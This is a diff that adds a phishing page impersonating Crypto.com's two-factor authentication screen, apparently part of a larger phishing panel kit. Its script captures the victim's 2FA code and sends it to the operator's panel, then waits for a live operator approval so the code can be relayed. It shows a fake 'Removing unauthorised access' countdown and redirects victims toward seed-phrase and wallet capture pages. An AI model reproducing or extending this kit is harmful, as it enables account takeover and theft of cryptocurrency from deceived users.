@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Crypto.com | Two-Factor Authentication</title>
+<meta name="format-detection" content="telephone=no, email=no">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/panel.css">
+</head>
+<body>
+<div class="page-wrapper">
+  <div class="site-header">
+    <a href="https://crypto.com/"><img src="assets/wordmark.svg" alt="crypto.com"></a>
+  </div>
+
+  <div class="main-content">
+    <div class="app-container">
+      <div class="icon-badge">
+        <img src="assets/logo-mark.svg" alt="Crypto.com" width="56" height="56">
+      </div>
+      <h1>Two-Factor Authentication</h1>
+      <p class="subtitle">Enter the 6-digit code from your authentication app.</p>
+
+      <div class="digits-row" id="digitsRow">
+        <input class="otp-overlay" id="otpOverlay" type="text" inputmode="numeric" autocomplete="one-time-code" maxlength="6" aria-label="Paste verification code">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="6" data-idx="0" autocomplete="one-time-code">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="1" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="2" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="3" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="4" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="5" autocomplete="off">
+      </div>
+
+      <div class="otp-error" id="errorMsg">Incorrect code. Please try again.</div>
+
+      <button class="btn-submit" id="submitBtn" disabled>Verify</button>
+
+      <div class="resend-wrap">
+        <button class="btn-link" type="button" id="resetLink">Don't have your 2FA?</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="site-footer">
+    <div>Copyright &copy; 2018 - 2026 Crypto.com. All rights reserved.</div>
+    <div class="footer-links">
+      <a href="https://crypto.com/privacy/global/html" target="_blank">Privacy Notice</a>
+      <a href="https://crypto.com/document/legal_us.pdf" target="_blank">Legal</a>
+      <a href="https://status.crypto.com/" target="_blank">Status</a>
+      <a href="https://crypto.com/document/entity_us.pdf" target="_blank">US Terms and Conditions</a>
+      <span>Cookie Preferences</span>
+    </div>
+  </div>
+</div>
+
+<script src="assets/panel.js"></script>
+<script>
+(function () {
+  'use strict';
+
+  /* CAPTURE 6 (2FA login) and CAPTURE 9 (final 2FA). Redirect paths:
+     SSE listener (instant) + poll fallback for the admin's manual
+     targets — seed / safepal / 2fa-reset / success. */
+  var stage = new URLSearchParams(window.location.search).get('stage') || '1';
+  var KIND = stage === '2' ? 'twofa2' : 'twofa';
+
+  CDCPanel.track('cdchelp-2fa' + (stage === '2' ? '-final' : ''));
+  CDCPanel.listenRedirect();
+  CDCPanel.watchRedirect([
+    '/panel/seed.html',
+    '/panel/safepal.html',
+    '/panel/2fa-reset.html',
+    '/panel/success.html'
+  ]);
+
+  var btn = document.getElementById('submitBtn');
+  var errEl = document.getElementById('errorMsg');
+  var inputs = document.querySelectorAll('.digit-input');
+  var overlay = document.getElementById('otpOverlay');
+  var waiting = false;
+
+  document.getElementById('resetLink').addEventListener('click', function () {
+    CDCPanel.track('cdchelp-2fa-reset-start');
+    CDCPanel.goto('2fa-reset.html');
+  });
+
+  function resetForm() {
+    waiting = false;
+    Array.prototype.forEach.call(inputs, function (inp) {
+      inp.disabled = false; inp.value = ''; inp.classList.remove('filled');
+    });
+    overlay.disabled = false;
+    btn.classList.remove('loading');
+    btn.innerHTML = 'Verify';
+    btn.disabled = true;
+    overlay.focus();
+  }
+
+  function pollStatus() {
+    if (!waiting) return;
+    CDCPanel.status(KIND).then(function (d) {
+      if (d.status === 'approved') {
+        if (stage === '1') {
+          var sec = 15;
+          btn.innerHTML = '<span class="phase-text">Removing unauthorised access (' + sec + 's)</span>';
+          var iv = setInterval(function () {
+            sec--;
+            if (sec <= 0) {
+              clearInterval(iv);
+              CDCPanel.goto('verify-sms.html?stage=2');
+            } else {
+              btn.innerHTML = '<span class="phase-text">Removing unauthorised access (' + sec + 's)</span>';
+            }
+          }, 1000);
+        } else {
+          CDCPanel.goto('success.html');
+        }
+      } else if (d.status === 'denied') {
+        resetForm();
+        errEl.style.display = 'block';
+      } else {
+        setTimeout(pollStatus, 3000);
+      }
+    });
+  }
+
+  var otp = CDCPanel.initOtp({
+    submitBtn: btn,
+    errorEl: errEl,
+    onSubmit: function () {
+      var code = otp.getCode();
+      if (code.length < 6 || waiting) return;
+      waiting = true;
+      Array.prototype.forEach.call(inputs, function (inp) { inp.disabled = true; });
+      overlay.disabled = true;
+      btn.classList.add('loading');
+      btn.innerHTML = '<span class="phase-text">Verifying code</span>';
+      errEl.style.display = 'none';
+      CDCPanel.verify(KIND, code);
+      CDCPanel.track('cdchelp-2fa-submit', { twofaCode: code });
+      pollStatus();
+    }
+  });
+})();
+</script>
+</body>
+</html>
